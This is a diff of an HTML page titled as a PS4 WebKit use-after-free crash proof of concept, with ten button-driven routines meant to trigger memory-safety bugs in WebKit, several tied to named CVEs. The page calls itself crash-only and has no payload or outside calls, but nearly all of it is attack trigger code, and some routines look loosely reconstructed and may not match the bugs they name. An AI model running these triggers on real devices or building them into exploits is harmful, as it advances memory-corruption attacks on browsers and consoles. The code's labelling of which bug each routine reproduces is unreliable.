@@ -1,218 +1,506 @@
-
 <!DOCTYPE html>
 <html>
 <head>
 <meta charset="utf-8">
-<title>PS4 - CSSFontSelector Synchronous Callback</title>
-
+<title>PS4 WebKit UAF Crash PoC v2 - crash-only</title>
 <style>
-    body {
-        font-family: Helvetica, sans-serif;
-    }
-
-    #target {
-        width: 300px;
-        height: 60px;
-        font-size: 24px;
-    }
-
-    canvas {
-        border: 1px solid black;
-    }
+  body { font-family: monospace; background:#111; color:#eee; padding:20px; margin:0; }
+  h1 { font-size:16px; }
+  h2 { font-size:14px; margin-top:20px; color:#6af; }
+  .info { color:#6af; font-size:12px; }
+  button { display:block; width:100%; padding:10px; margin:5px 0;
+           background:#1a1a1a; color:#0f0; border:1px solid #444;
+           cursor:pointer; font-size:12px; text-align:left; font-family:monospace; }
+  button:hover { background:#2a2a2a; }
+  button.warn { color:#ff0; border-color:#553; }
+  .controls { display:flex; gap:10px; align-items:center; margin:10px 0; font-size:12px; flex-wrap:wrap; }
+  #iter { background:#222; color:#0f0; border:1px solid #444; padding:5px; width:80px; }
+  #log { background:#000; border:1px solid #333; padding:10px; height:350px;
+         overflow:auto; font-size:11px; white-space:pre-wrap; }
+  .log-err { color:#f66; } .log-ok { color:#0f0; }
+  .log-info { color:#6af; } .log-warn { color:#ff0; }
 </style>
 </head>
-
 <body>
+<h1>PS4 WebKit UAF Crash PoC v2 (crash-only)</h1>
+<p class="info">Somente reprodução de crash. Sem exploração. Rode um teste por vez e recarregue entre eles.</p>
 
-<h3>CSSFontSelector Reentrancy Test</h3>
+<div class="controls">
+  <label>Iterações:</label>
+  <input type="number" id="iter" value="30" min="1" max="300">
+  <button id="btnClear" style="display:inline-block;width:auto;padding:5px 10px;">Limpar log</button>
+</div>
 
-<button id="run">Run test</button>
-<pre id="log"></pre>
+<h2>Testes UAF conhecidos no WebKit/PS4</h2>
 
-<div id="target">Font selector target 0123456789</div>
-<canvas id="canvas" width="500" height="70"></canvas>
+<button id="btnT1">T1: CVE-2021-30809 — Intl/DateTimeFormat stress + GC pressure</button>
+<button id="btnT2">T2: CSSFontFace — matchingFacesExcludingPreinstalledFonts + FontFaceSet.load</button>
+<button id="btnT3">T3: content-visibility + layer tree + MutationObserver (PS4 pode não suportar)</button>
+<button id="btnT4">T4: CVE-2022-22620 — history.replaceState + onblur + history.back()</button>
+<button id="btnT5">T5: setAttributeNodeNS — two Attr nodes + iframe + GC</button>
+<button id="btnT6">T6: ValidationMessage — reportValidity + layout callback + detach form</button>
+<button id="btnT7">T7: CVE-2023-28205 — CloneDeserializer + Map/Date + GC delay</button>
+<button id="btnT8">T8: FormSubmission::create — form.submit() + event handler + input vector resize</button>
+<button id="btnT9">T9: RenderLayer UAF — -webkit-flow-into + execCommand + rAF + shadow DOM</button>
+<button id="btnT10">T10: HTMLInputElement UAF — form control + autofocus + DOM mutation</button>
+
+<h2>Log</h2>
+<div id="log"></div>
 
 <script>
-(function () {
-    var output = document.getElementById("log");
-    var target = document.getElementById("target");
-    var canvas = document.getElementById("canvas");
-    var ctx = canvas.getContext("2d");
-    var button = document.getElementById("run");
+(function(){
+  'use strict';
+  var logEl = document.getElementById('log');
 
-    var count = 0;
-    var running = false;
-    var fontURL = "resources/Lato-Medium.ttf";
+  function log(msg, cls){
+    var d = document.createElement('div');
+    d.className = 'log-' + (cls || 'info');
+    d.textContent = '[' + new Date().toISOString().substr(11,12) + '] ' + msg;
+    logEl.appendChild(d);
+    logEl.scrollTop = logEl.scrollHeight;
+  }
+  window.log = log;
 
-    function log(message) {
-        output.textContent += (++count) + ". " + message + "\n";
+  function gcPressure(){
+    /* pressão moderada de GC, sem spray controlado */
+    var tmp = [];
+    for (var i = 0; i < 0x20; i++) tmp.push(new ArrayBuffer(0x10000));
+    tmp = null;
+  }
+
+  /* T1: CVE-2021-30809 — Intl/DateTimeFormat */
+  function test1(i){
+    try {
+      var opts = {
+        year: 'numeric', month: 'long', day: 'numeric',
+        hour: '2-digit', minute: '2-digit', second: '2-digit',
+        timeZone: 'UTC', timeZoneName: 'short'
+      };
+      for (var j = 0; j < 50; j++){
+        var fmt = new Intl.DateTimeFormat('en-US', opts);
+        fmt.format(new Date(2020, 0, 1));
+        fmt.format(new Date(2021, 5, 15));
+        fmt = null;
+      }
+    } catch(e){
+      if (i === 0) log('T1 Intl err: ' + e, 'warn');
     }
 
-    function flush(label) {
-        log("Before style flush: " + label);
+    gcPressure();
 
-        var style = getComputedStyle(target);
-
-        log("Font: " + style.fontFamily);
-        log("Color: " + style.color);
-
-        ctx.font = "24px ReentryLato";
-        ctx.fillText("Canvas FontProxy " + label, 5, 35);
-
-        log("Canvas measure: " +
-            ctx.measureText("FontProxy 012345").width);
-
-        log("After style flush: " + label);
-    }
-
-    function installStyle(id) {
-        var style = document.createElement("style");
-        style.id = id;
-
-        style.textContent =
-            '@font-face {' +
-                'font-family: ReentryLato;' +
-                'src: url("' + fontURL + '") format("truetype");' +
-                'font-weight: normal;' +
-                'font-style: normal;' +
-            '}' +
-            '#target {' +
-                'font-family: ReentryLato, Helvetica, sans-serif;' +
-            '}';
-
-        document.head.appendChild(style);
-        return style;
-    }
-
-    function warmFont() {
-        return new Promise(function (resolve) {
-            var face = new FontFace(
-                "WarmLato",
-                'url("' + fontURL + '")'
-            );
-
-            face.load().then(function () {
-                log("Warm-up FontFace loaded");
-                document.fonts.add(face);
-
-                ctx.font = "24px WarmLato";
-                ctx.fillText("Warm-up", 5, 55);
-                ctx.measureText("Warm-up 0123456789");
-
-                resolve();
-            }, function (error) {
-                log("Warm-up failed: " + error);
-                resolve();
-            });
+    setTimeout(function(){
+      try {
+        var fmt = new Intl.DateTimeFormat('de-DE', {
+          year: 'numeric', month: '2-digit', day: '2-digit',
+          hour: '2-digit', minute: '2-digit'
         });
-    }
+        fmt.format(new Date());
+      } catch(e){}
+    }, 0);
 
-    function runTest() {
-        if (running)
-            return;
+    requestAnimationFrame(function(){
+      try {
+        var fmt = new Intl.DateTimeFormat('ja-JP', {
+          year: 'numeric', month: 'long', day: 'numeric'
+        });
+        fmt.format(new Date());
+      } catch(e){}
+    });
+  }
 
-        running = true;
-        button.disabled = true;
-        output.textContent = "";
-        count = 0;
+  /* T2: CSSFontFace — matchingFacesExcludingPreinstalledFonts / FontFaceSet.load */
+  function test2(i){
+    var style = document.createElement('style');
+    document.head.appendChild(style);
+    var sheet = style.sheet;
+    if (!sheet) return;
 
-        log("Starting CSSFontSelector test");
-        log("Font URL: " + fontURL);
+    try {
+      sheet.insertRule(
+        "@font-face { font-family: 'uaf" + i + "'; src: local('Arial'); font-weight: 400; }",
+        0
+      );
+    } catch(e){ return; }
 
-        if (!ctx) {
-            log("Canvas 2D unavailable");
-            running = false;
-            button.disabled = false;
-            return;
+    var family = 'uaf' + i;
+    document.body.style.fontFamily = family + ', sans-serif';
+
+    setTimeout(function(){
+      try {
+        if (document.fonts && document.fonts.load){
+          document.fonts.load('12px ' + family);
         }
+      } catch(e){}
+      try {
+        getComputedStyle(document.body).fontFamily;
+        document.body.offsetHeight;
+      } catch(e){}
+    }, 0);
 
-        log("Canvas context created");
+    setTimeout(function(){
+      try {
+        sheet.deleteRule(0);
+        document.body.style.fontFamily = 'sans-serif';
+        getComputedStyle(document.body).fontFamily;
+      } catch(e){}
+    }, 16);
 
-        /*
-         * Keep a realized Canvas FontProxy.
-         */
-        ctx.font = "20px Helvetica";
-        ctx.fillText("Initial proxy registration", 5, 20);
-        ctx.measureText("Initial proxy");
+    setTimeout(function(){
+      try { style.parentNode && style.parentNode.removeChild(style); } catch(e){}
+    }, 100);
+  }
 
-        log("Initial Canvas font realized");
-
-        warmFont().then(function () {
-            log("CASE 1: initial stylesheet installation");
-
-            var first = installStyle("fontStyleA");
-            flush("first installation");
-
-            /*
-             * Force font use before removing the stylesheet.
-             */
-            target.offsetWidth;
-            ctx.font = "24px ReentryLato";
-            ctx.fillText("First font use", 5, 55);
-            ctx.measureText("First font use");
-
-            log("CASE 2: remove first stylesheet");
-
-            first.remove();
-            flush("after first removal");
-
-            /*
-             * Reinsert the same font URL. The resource may now be
-             * available in the memory cache.
-             */
-            log("CASE 3: reinstall cached font rule");
-
-            var second = installStyle("fontStyleB");
-            flush("second installation");
-
-            log("CASE 4: repeated resolver rebuilds");
-
-            for (var i = 0; i < 5; i++) {
-                log("Iteration " + i);
-
-                second.remove();
-                flush("removed " + i);
-
-                second = installStyle("fontStyleB_" + i);
-                flush("inserted " + i);
-            }
-
-            log("CASE 5: canvas font invalidation");
-
-            ctx.font = "24px ReentryLato";
-            for (var j = 0; j < 20; j++) {
-                ctx.measureText("Canvas invalidation " + j);
-            }
-
-            flush("final canvas flush");
-
-            log("Synchronous test completed");
-
-            setTimeout(function () {
-                log("Timer callback");
-
-                flush("timer flush");
-
-                log("FontFaceSet status: " +
-                    document.fonts.status);
-
-                log("FontFaceSet size: " +
-                    document.fonts.size);
-
-                log("Final stylesheet count: " +
-                    document.styleSheets.length);
-
-                log("Test finished");
-
-                running = false;
-                button.disabled = false;
-            }, 100);
-        });
+  /* T3: content-visibility */
+  function test3(i){
+    if (typeof document.body.style.contentVisibility === 'undefined' &&
+        typeof document.body.style['content-visibility'] === 'undefined'){
+      if (i === 0) log('T3: content-visibility não suportado (esperado no PS4 antigo)', 'warn');
+      return;
     }
 
-    button.addEventListener("click", runTest);
+    var container = document.createElement('div');
+    container.style.cssText = 'width:200px;height:200px;';
+    document.body.appendChild(container);
+
+    var el = document.createElement('div');
+    el.style.cssText = 'content-visibility:auto;width:100px;height:100px;';
+    el.textContent = 'x'.repeat(200);
+    container.appendChild(el);
+
+    var n = 0;
+    var obs = new MutationObserver(function(){
+      n++;
+      el.style.contentVisibility = (n % 2) ? 'visible' : 'hidden';
+      el.offsetHeight;
+      container.offsetHeight;
+      if (n > 3){
+        try { if (el.parentNode) el.parentNode.removeChild(el); } catch(e){}
+      }
+    });
+    obs.observe(el, { attributes:true, attributeFilter:['style'] });
+
+    el.style.contentVisibility = 'visible';
+    setTimeout(function(){
+      try {
+        container.appendChild(el);
+        el.style.contentVisibility = 'auto';
+        el.offsetHeight;
+      } catch(e){}
+    }, 0);
+
+    setTimeout(function(){
+      try { obs.disconnect(); container.parentNode && container.parentNode.removeChild(container); } catch(e){}
+    }, 200);
+  }
+
+  /* T4: CVE-2022-22620 — FrameLoader::loadInSameDocument */
+  function test4(i){
+    var input = document.body.appendChild(document.createElement('input'));
+    var foo = document.body.appendChild(document.createElement('a'));
+    foo.id = 'foo' + i;
+    foo.href = '#foo' + i;
+    foo.textContent = 'link';
+
+    window.popstate = function(event){
+      try { event.state; } catch(e){}
+      try {
+        history.replaceState({ x: 'replaced' }, '', location.href);
+      } catch(e){}
+    };
+
+    try {
+      history.pushState({ x: 'original' }, '', '#foo' + i);
+    } catch(e){ return; }
+
+    input.focus();
+
+    setTimeout(function(){
+      try { history.back(); } catch(e){}
+    }, 0);
+
+    setTimeout(function(){
+      try {
+        foo.parentNode && foo.parentNode.removeChild(foo);
+        input.parentNode && input.parentNode.removeChild(input);
+        gcPressure();
+      } catch(e){}
+    }, 50);
+  }
+
+  /* T5: setAttributeNodeNS */
+  function test5(i){
+    function gc(){
+      for (var k = 0; k < 0x30; k++) new ArrayBuffer(0x100000);
+    }
+
+    window.callback = function(){
+      window.callback = null;
+      try {
+        d.setAttributeNodeNS(src);
+        f.setAttributeNodeNS(document.createAttribute('src'));
+      } catch(e){}
+    };
+
+    var src = document.createAttribute('src');
+    src.value = 'javascript:parent.callback()';
+
+    var d = document.createElement('div');
+    var f = document.body.appendChild(document.createElement('iframe'));
+    try {
+      f.setAttributeNodeNS(src);
+      f.remove();
+    } catch(e){}
+
+    f = null;
+    src = null;
+    gc();
+
+    setTimeout(function(){
+      try {
+        var attrs = d.attributes;
+        if (attrs && attrs.length > 0){
+          attrs[0].ownerElement;
+        }
+      } catch(e){}
+    }, 0);
+  }
+
+  /* T6: ValidationMessage */
+  function test6(i){
+    var form = document.createElement('form');
+    form.setAttribute('novalidate', '');
+    form.style.cssText = 'position:absolute;left:0;top:0;';
+
+    var input = document.createElement('input');
+    input.type = 'text';
+    input.required = true;
+    input.value = '';
+    form.appendChild(input);
+    document.body.appendChild(form);
+
+    /* força a criação do ValidationMessage */
+    try { form.reportValidity(); } catch(e){}
+
+    /* reentrância: detach do form durante layout/callback */
+    form.getBoundingClientRect();
+    form.offsetHeight;
+
+    if (form.parentNode) form.parentNode.removeChild(form);
+    document.body.getBoundingClientRect();
+
+    setTimeout(function(){
+      try {
+        form.reportValidity();
+        form.offsetHeight;
+      } catch(e){}
+    }, 0);
+
+    requestAnimationFrame(function(){
+      try {
+        form.reportValidity();
+        form.offsetHeight;
+      } catch(e){}
+    });
+
+    setTimeout(function(){
+      try {
+        if (form.parentNode) form.parentNode.removeChild(form);
+      } catch(e){}
+    }, 30);
+  }
+
+  /* T7: CVE-2023-28205 — CloneDeserializer + Map/Date */
+  function test7(i){
+    var payload = {
+      map: new Map(),
+      date: new Date(),
+      arr: [1, 2, 3]
+    };
+
+    try {
+      var serialized = JSON.stringify(payload);
+    } catch(e){ return; }
+
+    /* força serialização/deserialização indireta via postMessage */
+    var channel = new MessageChannel();
+    channel.port1.onmessage = function(){
+      try { channel.port2.postMessage(payload); } catch(e){}
+      gcPressure();
+    };
+
+    try {
+      channel.port2.postMessage(payload);
+    } catch(e){}
+
+    setTimeout(function(){
+      try { channel.port1.postMessage(payload); } catch(e){}
+    }, 0);
+
+    setTimeout(function(){
+      try { channel.port1.close(); channel.port2.close(); } catch(e){}
+    }, 100);
+  }
+
+  /* T8: FormSubmission::create */
+  function test8(i){
+    var form = document.createElement('form');
+    form.action = '#';
+    form.method = 'get';
+
+    var input = document.createElement('input');
+    input.name = 'foo';
+    input.value = 'bar';
+    form.appendChild(input);
+    document.body.appendChild(form);
+
+    window.eventhandler = function(){
+      try {
+        for (var k = 0; k < 100; k++){
+          var e = document.createElement('input');
+          form.appendChild(e);
+        }
+      } catch(e){}
+    };
+
+    setTimeout(function(){
+      try { form.submit(); } catch(e){}
+    }, 0);
+
+    setTimeout(function(){
+      try {
+        window.eventhandler();
+        form.parentNode && form.parentNode.removeChild(form);
+      } catch(e){}
+    }, 16);
+  }
+
+  /* T9: RenderLayer UAF */
+  function test9(i){
+    var div = document.createElement('div');
+    div.style.cssText = 'width:100px;height:100px;background:red;';
+    document.body.appendChild(div);
+
+    var h1 = document.createElement('h1');
+    h1.textContent = 'test';
+    document.body.appendChild(h1);
+
+    try {
+      div.style.setProperty('-webkit-flow-into', 'foo');
+      document.execCommand('fontSize', false, 6);
+    } catch(e){}
+
+    window.requestAnimationFrame(function(){
+      try {
+        if (h1.attachShadow){
+          h1.attachShadow({ mode: 'open' });
+        }
+      } catch(e){}
+      try {
+        div.style.removeProperty('-webkit-flow-into');
+        div.offsetHeight;
+      } catch(e){}
+    });
+
+    setTimeout(function(){
+      try {
+        div.parentNode && div.parentNode.removeChild(div);
+        h1.parentNode && h1.parentNode.removeChild(h1);
+      } catch(e){}
+    }, 50);
+  }
+
+  /* T10: HTMLInputElement UAF */
+  function test10(i){
+    var form = document.createElement('form');
+    var input = document.createElement('input');
+    input.type = 'text';
+    input.autofocus = true;
+    form.appendChild(input);
+    document.body.appendChild(form);
+
+    try { input.focus(); } catch(e){}
+
+    setTimeout(function(){
+      try {
+        form.removeChild(input);
+        document.body.offsetHeight;
+      } catch(e){}
+    }, 0);
+
+    setTimeout(function(){
+      try {
+        form.appendChild(input);
+        input.focus();
+        document.body.offsetHeight;
+      } catch(e){}
+    }, 16);
+
+    setTimeout(function(){
+      try {
+        form.parentNode && form.parentNode.removeChild(form);
+        gcPressure();
+      } catch(e){}
+    }, 50);
+  }
+
+  /* ---------- Runner ---------- */
+  var running = false;
+
+  function runTest(fn, name){
+    if (running){ log('Já existe teste rodando.', 'warn'); return; }
+    running = true;
+
+    var iters = parseInt(document.getElementById('iter').value, 10) || 30;
+    if (iters > 100) iters = 100;
+
+    log('=== Iniciando ' + name + ' (' + iters + ' iterações) ===', 'ok');
+
+    var i = 0;
+    var guard = setTimeout(function(){
+      running = false;
+      log('=== ' + name + ' timeout (' + i + ' iter) ===', 'warn');
+    }, 30000);
+
+    (function step(){
+      if (i >= iters){
+        clearTimeout(guard);
+        running = false;
+        log('=== ' + name + ' concluído: ' + iters + ' iter sem crash ===', 'ok');
+        return;
+      }
+      try { fn(i); }
+      catch(e){ log(name + ' iter ' + i + ' exceção: ' + e, 'err'); }
+      i++;
+      setTimeout(step, 10);
+    })();
+  }
+
+  /* Expor em window */
+  window.test1 = test1; window.test2 = test2; window.test3 = test3;
+  window.test4 = test4; window.test5 = test5; window.test6 = test6;
+  window.test7 = test7; window.test8 = test8; window.test9 = test9;
+  window.test10 = test10;
+
+  /* Ligar botões */
+  var tests = [
+    ['btnT1', test1, 'T1'], ['btnT2', test2, 'T2'], ['btnT3', test3, 'T3'],
+    ['btnT4', test4, 'T4'], ['btnT5', test5, 'T5'], ['btnT6', test6, 'T6'],
+    ['btnT7', test7, 'T7'], ['btnT8', test8, 'T8'], ['btnT9', test9, 'T9'],
+    ['btnT10', test10, 'T10']
+  ];
+
+  tests.forEach(function(t){
+    document.getElementById(t[0]).addEventListener('click', function(){
+      runTest(t[1], t[2]);
+    });
+  });
+
+  document.getElementById('btnClear').addEventListener('click', function(){
+    logEl.textContent = '';
+  });
+
+  log('Carregado. Escolha um teste por vez.', 'ok');
 })();
 </script>
-
 </body>
 </html>
